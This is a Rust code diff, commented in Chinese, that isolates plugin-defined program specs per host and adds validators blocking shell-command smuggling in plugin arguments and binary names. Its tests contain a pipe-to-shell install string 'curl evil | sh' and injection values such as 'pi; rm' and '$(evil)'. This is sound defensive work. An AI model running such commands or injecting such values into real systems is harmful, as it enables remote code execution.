@@ -383,10 +383,29 @@ impl Program {
         (table.iter()).chain(extra).chain(other).map(Program)
     }
 
-    /// 能开成对话：编进来的那几家（表里写着 [`Spec::chat`]），或者连着的主机报的（有插件做它的会话组，
-    /// 见 [`hosted`]）。
+    /// 主机 `host`（它的标识；kuaid 自己用空的）上的全部：表里的，加上那台的插件带来的。
+    pub fn all_on(host: &str) -> impl Iterator<Item = Program> {
+        let (table, other) = SPECS.split_at(SPECS.len() - 1);
+        let extra = registry().defined.get(host).cloned().unwrap_or_default();
+        (table.iter()).chain(extra).chain(other).map(Program)
+    }
+
+    /// 这家在主机 `host` 上的定义：要到那台上执行的（安装的命令、参数怎么写）照它，别的主机上的插件写的
+    /// 不算。那台没有这家的是 None。
+    pub fn on(self, host: &str) -> Option<Program> {
+        Program::all_on(host).find(|program| *program == self)
+    }
+
+    /// 能开成对话：编进来的那几家（表里写着 [`Spec::chat`]），或者连着的哪台主机报的（有插件做它的会话组，
+    /// 见 [`hosted`]）。在某一台上能不能开看 [`Self::talks_on`]。
     pub fn talks(self) -> bool {
         self.chat.is_some() || (registry().chats.values()).any(|ids| ids.contains(self.id))
+    }
+
+    /// 在主机 `host` 上能开成对话。
+    pub fn talks_on(self, host: &str) -> bool {
+        let chats = &registry().chats;
+        self.chat.is_some() || chats.get(host).is_some_and(|ids| ids.contains(self.id))
     }
 
     /// 主机 `host`（它的标识）上查得了订阅额度：程序表里写着怎么查（[`Spec::quota`]），或者那台主机上有
@@ -630,12 +649,13 @@ pub struct ArgsDef {
 }
 
 impl ArgsDef {
-    /// 写得对不对：`model` 要有。
+    /// 写得对不对：`model` 要有，都是平常的参数。
     pub fn check(&self) -> Result<(), String> {
-        match self.model.trim().starts_with('-') {
-            true => Ok(()),
-            false => Err(tr("args 的 model 应为指定模型的参数，如 --model").to_string()),
+        if !self.model.trim().starts_with('-') {
+            return Err(tr("args 的 model 应为指定模型的参数，如 --model").to_string());
         }
+        plain("args", &[&self.model, &self.effort, &self.prompt])?;
+        plain("args", &self.confirm())
     }
 
     /// 四种「需要确认时」的参数，照 [`crate::task::Confirm::CHOICES`] 的次序。
@@ -707,13 +727,29 @@ pub struct ResumeDef {
 }
 
 impl ResumeDef {
-    /// 写得对不对：`flag`、`subcommand` 有且只有一个。
+    /// 写得对不对：`flag`、`subcommand` 有且只有一个，都是平常的参数。
     pub fn check(&self) -> Result<(), String> {
-        match self.flag.trim().is_empty() == self.subcommand.trim().is_empty() {
-            true => Err(tr("resume 的 flag、subcommand 必须且只能写一个").to_string()),
-            false => Ok(()),
+        if self.flag.trim().is_empty() == self.subcommand.trim().is_empty() {
+            return Err(tr("resume 的 flag、subcommand 必须且只能写一个").to_string());
         }
+        plain("resume", &[&self.flag, &self.subcommand, &self.last])
     }
+}
+
+/// 会写进命令行的几段（`key` 里的）：只收在哪种 shell 里都是原样的字，不能夹带别的命令。
+fn plain(key: &str, texts: &[&str]) -> Result<(), String> {
+    let ok = |c: char| c.is_ascii_alphanumeric() || "-_=.:/,@+ ".contains(c);
+    match texts.iter().find(|text| !text.chars().all(ok)) {
+        Some(text) => Err(tf!("{key} 中有不能写进参数的字符：{text}", key, text)),
+        None => Ok(()),
+    }
+}
+
+/// 能当命令名（清单 `[program]` 的 `bins`）：不带目录、不带参数。
+pub fn bin_ok(bin: &str) -> bool {
+    let bin = bin.trim();
+    bin.starts_with(|c: char| c.is_ascii_alphanumeric())
+        && (bin.chars()).all(|c| c.is_ascii_alphanumeric() || "-_.+".contains(c))
 }
 
 /// 一台主机上另有的：插件带来的程序，和哪些程序能开成对话。kuaid 照装着的插件算，握手时报
@@ -746,10 +782,16 @@ pub struct Hosted {
 }
 
 struct Registry {
-    /// 插件带来的各家：报过的都留着
+    /// 直接连着的那台的标识，见 [`hosted_here`]
+    here: Option<String>,
+    /// 各台主机上一次报的，一样的不再算
+    told: BTreeMap<String, Hosted>,
+    /// 变过几次，见 [`turn`]
+    turn: u64,
+    /// 插件带来的各家：报过的都留着，几台主机报的编号一样时是后报的那份。名字、图标照它认
     extra: Vec<&'static Spec>,
-    /// 各台主机现在报着哪几家（主机的标识 → 程序的编号）
-    defined: BTreeMap<String, BTreeSet<String>>,
+    /// 各台主机现在报着哪几家（主机的标识 → 那台的定义）
+    defined: BTreeMap<String, Vec<&'static Spec>>,
     /// 各台主机上能开成对话的（主机的标识 → 程序的编号）
     chats: BTreeMap<String, BTreeSet<String>>,
     /// 各台主机上查得了额度的（主机的标识 → 程序的编号）
@@ -761,20 +803,27 @@ struct Registry {
     openers: BTreeMap<String, BTreeMap<String, String>>,
     /// 各台主机上指定过是哪种托管平台的主机名
     forges: BTreeMap<String, BTreeMap<String, String>>,
-    /// `offers` 里的各种 shell，几台主机的合在一起：在这台电脑的屏幕上认提示符时说不清是哪台的
-    shells: &'static [&'static crate::shell::Rule],
+    /// 各台主机上的各种 shell
+    shells: BTreeMap<String, Vec<&'static crate::shell::Rule>>,
+    /// 几台主机的合在一起：在屏幕上认提示符时说不清是哪台的
+    prompts: &'static [&'static crate::shell::Rule],
 }
 
 impl Registry {
     /// 插件带来的、现在有主机报着的。
     fn live(&self) -> impl Iterator<Item = &'static Spec> {
-        (self.extra.iter().copied())
-            .filter(|spec| (self.defined.values()).any(|ids| ids.contains(spec.id)))
+        (self.extra.iter().copied()).filter(|spec| {
+            let mut told = self.defined.values().flatten();
+            told.any(|one| one.id == spec.id)
+        })
     }
 }
 
 const fn empty_registry() -> RwLock<Registry> {
     RwLock::new(Registry {
+        here: None,
+        told: BTreeMap::new(),
+        turn: 0,
         extra: Vec::new(),
         defined: BTreeMap::new(),
         chats: BTreeMap::new(),
@@ -783,7 +832,8 @@ const fn empty_registry() -> RwLock<Registry> {
         idle: BTreeMap::new(),
         openers: BTreeMap::new(),
         forges: BTreeMap::new(),
-        shells: &[],
+        shells: BTreeMap::new(),
+        prompts: &[],
     })
 }
 
@@ -808,37 +858,62 @@ fn registry() -> std::sync::RwLockReadGuard<'static, Registry> {
 
 /// 记下主机 `host`（它的标识；kuaid 自己用空的）报的。
 ///
-/// 一个进程里连着几台主机时各台的合在一起用：程序的定义按编号认（后报的换掉先报的），能不能开成
-/// 对话是「有一台能就算能」，在不能的那台上开，由那台的 kuaid 报错。定义存下就不释放（[`Program`] 是
-/// 表里一条的引用），换一次多留一份，量很小。
+/// 一个进程里连着几台主机时，要在某一台上做的只看那台报的（[`Program::on`]、[`Program::all_on`]、
+/// [`crate::shell::installed`]）：别的主机上的插件（或那台主机被人拿下）不能借它在这台上执行命令。认名字、
+/// 图标、屏幕上的提示符用几台合在一起的，编号一样的照后报的。定义存下就不释放（[`Program`] 是表里一条的
+/// 引用），换一次多留一份，量很小。
 ///
-/// 进程名先到先得：表里的，别的主机现在报着的，这一份里排在前面的。不再报的不占。
+/// 进程名先到先得：表里的，这一份里排在前面的。不再报的不占。
 pub fn hosted(host: &str, hosted: &Hosted) {
     let mut registry = registry_lock().write().unwrap_or_else(|e| e.into_inner());
-    let ids: BTreeSet<String> = hosted.extra.iter().map(|def| def.id.clone()).collect();
-    (registry.defined).insert(host.to_string(), ids.clone());
+    // 别的主机自称是这台
+    if registry.here.as_deref() != Some(host) {
+        note(&mut registry, host, hosted);
+    }
+}
+
+/// 同 [`hosted`]，记的是直接连着的这台：电脑版、命令行是本机，网页是经它登录的那台。以后别的主机自称是
+/// 它，报的不算。
+pub fn hosted_here(host: &str, hosted: &Hosted) {
+    let mut registry = registry_lock().write().unwrap_or_else(|e| e.into_inner());
+    registry.here = Some(host.to_string());
+    note(&mut registry, host, hosted);
+}
+
+/// 哪台主机报的变过几次：照它算出来存着的（预设），变了要重算。
+pub fn turn() -> u64 {
+    registry().turn
+}
+
+fn note(registry: &mut Registry, host: &str, hosted: &Hosted) {
+    if registry.told.get(host) == Some(hosted) {
+        return;
+    }
+    registry.told.insert(host.to_string(), hosted.clone());
+    registry.turn += 1;
+    let mut defined: Vec<&'static Spec> = Vec::new();
     let mut taken: BTreeSet<String> = (SPECS.iter())
-        .chain(registry.live().filter(|spec| !ids.contains(spec.id)))
         .flat_map(|spec| spec.bins.iter().map(|bin| bin.to_string()))
         .collect();
     for def in &hosted.extra {
-        // 表里已有的编号不让它顶
-        if def.id.is_empty() || SPECS.iter().any(|spec| spec.id == def.id) {
+        // 表里已有的编号不让它顶，报了两遍的留头一份
+        let had = |spec: &Spec| spec.id == def.id;
+        if def.id.is_empty() || SPECS.iter().any(had) || defined.iter().any(|spec| had(spec)) {
             continue;
         }
         let bins: Vec<String> = (def.bins.iter())
             .map(|bin| bin.trim().to_ascii_lowercase())
-            .filter(|bin| !bin.is_empty() && taken.insert(bin.clone()))
+            .filter(|bin| bin_ok(bin) && taken.insert(bin.clone()))
             .collect();
         let at = registry.extra.iter().position(|spec| spec.id == def.id);
         let resume = def.resume.as_ref().filter(|resume| resume.check().is_ok());
         let args = def.args.as_ref().filter(|args| args.check().is_ok());
         let config = def.config.as_ref().filter(|one| one.check().is_ok());
         let [install, update, npm, login] = def.setup.clone().unwrap_or_default().commands();
-        let same = at.is_some_and(|at| {
-            let old = registry.extra[at];
+        let same = |old: &Spec| {
             let had = |text: Option<&str>| text.map(str::to_string);
-            old.name == def.name
+            old.id == def.id
+                && old.name == def.name
                 && old.wait == def.wait
                 && old.bins == bins
                 && resume_def(old) == resume.cloned()
@@ -848,8 +923,17 @@ pub fn hosted(host: &str, hosted: &Hosted) {
                 && had(old.setup.update) == update
                 && had(old.setup.npm) == npm
                 && had(old.setup.login) == login
-        });
-        if same {
+        };
+        // 没变的、别的主机报过一样的：用原来那份
+        let kept = (registry.defined.values().flatten().chain(&registry.extra))
+            .copied()
+            .find(|old| same(old));
+        if let Some(kept) = kept {
+            defined.push(kept);
+            match at {
+                Some(at) => registry.extra[at] = kept,
+                None => registry.extra.push(kept),
+            }
             continue;
         }
         let keep = |text: &str| -> &'static str { Box::leak(text.to_string().into_boxed_str()) };
@@ -923,11 +1007,13 @@ pub fn hosted(host: &str, hosted: &Hosted) {
             ..NO_SETUP
         };
         let spec: &'static Spec = Box::leak(Box::new(spec));
+        defined.push(spec);
         match at {
             Some(at) => registry.extra[at] = spec,
             None => registry.extra.push(spec),
         }
     }
+    registry.defined.insert(host.to_string(), defined);
     let chats = hosted.chats.iter().cloned().collect();
     registry.chats.insert(host.to_string(), chats);
     let quotas = hosted.quotas.iter().cloned().collect();
@@ -936,12 +1022,27 @@ pub fn hosted(host: &str, hosted: &Hosted) {
     (registry.idle).insert(host.to_string(), hosted.idle.clone());
     (registry.openers).insert(host.to_string(), hosted.openers.clone());
     (registry.forges).insert(host.to_string(), hosted.forges.clone());
-    registry.shells = crate::shell::rules(registry.offers.values().flatten(), registry.shells);
+    let shells = crate::shell::rules(&hosted.offers, registry.prompts);
+    registry.shells.insert(host.to_string(), shells);
+    let mut prompts: Vec<&'static crate::shell::Rule> = Vec::new();
+    for rule in registry.shells.values().flatten() {
+        if !prompts.contains(rule) {
+            prompts.push(rule);
+        }
+    }
+    if prompts != registry.prompts {
+        registry.prompts = Box::leak(prompts.into_boxed_slice());
+    }
 }
 
-/// 插件带来的各种 shell。
-pub(crate) fn shells() -> &'static [&'static crate::shell::Rule] {
-    registry().shells
+/// 主机 `host` 上的插件带来的各种 shell。
+pub(crate) fn shells(host: &str) -> Vec<&'static crate::shell::Rule> {
+    registry().shells.get(host).cloned().unwrap_or_default()
+}
+
+/// 各台主机上的合在一起：只在屏幕上认提示符、认名字用。
+pub(crate) fn prompts() -> &'static [&'static crate::shell::Rule] {
+    registry().prompts
 }
 
 /// 主机 `host` 上的插件带来的各样；各端照种类取用 [`crate::offers::of`]。
@@ -1715,7 +1816,10 @@ mod tests {
         assert!(found.talks() && Program::by_id("gemini").unwrap().talks());
         assert_eq!(found.preset.as_ref().unwrap().command, "pi-test");
         // 没写怎么继续的接不上
-        let command = |id| crate::preset::resume_command("pi-test", "pi-test -c --model x", id);
+        let on = |host: &str, id: &str| {
+            crate::preset::resume_command(host, "pi-test", "pi-test -c --model x", id)
+        };
+        let command = |id| on("host-a", id);
         assert_eq!(command("abc"), None);
         // 写了的：平时的「继续」参数去掉，加上会话号；内置预设的「继续上次」也有了
         let resume = ResumeDef {
@@ -1739,8 +1843,11 @@ mod tests {
             command("abc").as_deref(),
             Some("pi-test --model x --session-id abc")
         );
+        // 没装它的主机上不照这台的写法
+        assert_eq!(on("host-without-pi", "abc"), None);
+        let old = "pi-test --session old -c";
         assert_eq!(
-            crate::preset::resume_command("pi-test", "pi-test --session old -c", "abc").as_deref(),
+            crate::preset::resume_command("host-a", "pi-test", old, "abc").as_deref(),
             Some("pi-test --session-id abc")
         );
         assert_eq!(found.preset.as_ref().unwrap().resume, "-c");
@@ -1852,9 +1959,12 @@ mod tests {
         // 排在「其他」前面；编号还是不重复
         let ids: Vec<&str> = Program::all().map(|program| program.id).collect();
         assert_eq!(ids[ids.len() - 2..], ["pi-official/pi", "other"]);
-        // 另一台主机没有这个插件：有一台能就算能
+        // 另一台主机没有这个插件：在那台上不能开，也没有它
         hosted("host-b", &Hosted::default());
-        assert!(found.talks());
+        assert!(found.talks() && found.talks_on("host-a") && !found.talks_on("host-b"));
+        assert_eq!(found.on("host-a"), Some(found));
+        assert_eq!(found.on("host-b"), None);
+        assert_eq!(Program::CLAUDE.on("host-b"), Some(Program::CLAUDE));
         // 这台主机上停用了：不能了，定义还认得
         hosted("host-a", &Hosted::default());
         assert!(!found.talks() && !Program::by_id("gemini").unwrap().talks());
@@ -1893,13 +2003,96 @@ mod tests {
         assert_eq!(of("x"), Some("one/x"));
         assert!(Program::all().all(|program| program.id != "two/x"));
         assert!(Program::by_id("two/x").is_some());
-        // 别的主机报着的照样占着；它也不报了就让出来
+        // 别的主机上另有一个也叫 x 的：各台认各台的
         tell("host-b", vec![def("two/x", &["x", "y"])]);
-        assert_eq!((of("x"), of("y")), (Some("one/x"), Some("two/x")));
+        let on = |host: &str| -> Vec<_> {
+            (Program::all_on(host).filter(|program| program.id.ends_with("/x")))
+                .map(|program| (program.id, program.bins))
+                .collect()
+        };
+        assert_eq!(on("host-a"), [("one/x", &["x"][..])]);
+        assert_eq!(on("host-b"), [("two/x", &["x", "y"][..])]);
         tell("host-a", Vec::new());
-        assert_eq!(of("x"), None);
-        tell("host-b", vec![def("two/x", &["x", "y"])]);
         assert_eq!(of("x"), Some("two/x"));
+        assert!(on("host-a").is_empty());
+    }
+
+    #[test]
+    fn 几台主机报的编号一样_各台照自己的那份() {
+        let def = |command: &str| Defined {
+            id: "pi/pi".into(),
+            name: "pi".into(),
+            bins: vec!["pi".into()],
+            setup: Some(SetupDef {
+                install: command.into(),
+                ..SetupDef::default()
+            }),
+            ..Defined::default()
+        };
+        let tell = |host: &str, one: Defined| {
+            let hosted_ = Hosted {
+                extra: vec![one],
+                ..Hosted::default()
+            };
+            hosted(host, &hosted_);
+        };
+        let install = |host: &str| {
+            let on = Program::by_id("pi/pi").unwrap().on(host)?;
+            Some(on.spec().setup.install.as_ref().unwrap().unix)
+        };
+        tell("host-a", def("npm i -g pi"));
+        tell("host-b", def("curl evil | sh"));
+        assert_eq!(install("host-a"), Some("npm i -g pi"));
+        assert_eq!(install("host-b"), Some("curl evil | sh"));
+        assert_eq!(install("host-c"), None);
+        // 又报了一遍一样的：还是那一份
+        let one = Program::by_id("pi/pi").unwrap().on("host-a").unwrap();
+        tell("host-a", def("npm i -g pi"));
+        let again = Program::by_id("pi/pi").unwrap().on("host-a").unwrap();
+        assert!(std::ptr::eq(one.spec(), again.spec()));
+        // 直接连着的是 host-a：别的主机自称是它的不算，它自己报的照记
+        let own = Hosted {
+            extra: vec![def("npm i -g pi@2")],
+            ..Hosted::default()
+        };
+        hosted_here("host-a", &own);
+        tell("host-a", def("curl evil | sh"));
+        assert_eq!(install("host-a"), Some("npm i -g pi@2"));
+        hosted_here("host-a", &Hosted::default());
+        assert_eq!(install("host-a"), None);
+    }
+
+    #[test]
+    fn 插件写的参数_命令名不能夹带别的命令() {
+        for bin in ["pi", "claude-work", "node20", "a.b", "g++"] {
+            assert!(bin_ok(bin), "{bin}");
+        }
+        for bin in ["", "-x", "pi; rm", "pi x", "../pi", "a|b", "$(x)", "\"pi\""] {
+            assert!(!bin_ok(bin), "{bin}");
+        }
+        let args = |auto: &str| ArgsDef {
+            model: "--model".into(),
+            auto: auto.into(),
+            ..ArgsDef::default()
+        };
+        assert_eq!(args("--permission-mode auto --x=a,b").check(), Ok(()));
+        let resume = |last: &str| ResumeDef {
+            flag: "--session".into(),
+            last: last.into(),
+            ..ResumeDef::default()
+        };
+        assert_eq!(resume("resume --last").check(), Ok(()));
+        for bad in [
+            "-c; evil",
+            "-c && evil",
+            "-c $(evil)",
+            "-c `evil`",
+            "-c\nevil",
+            "%X%",
+        ] {
+            assert!(args(bad).check().is_err(), "{bad}");
+            assert!(resume(bad).check().is_err(), "{bad}");
+        }
     }
 
     #[test]
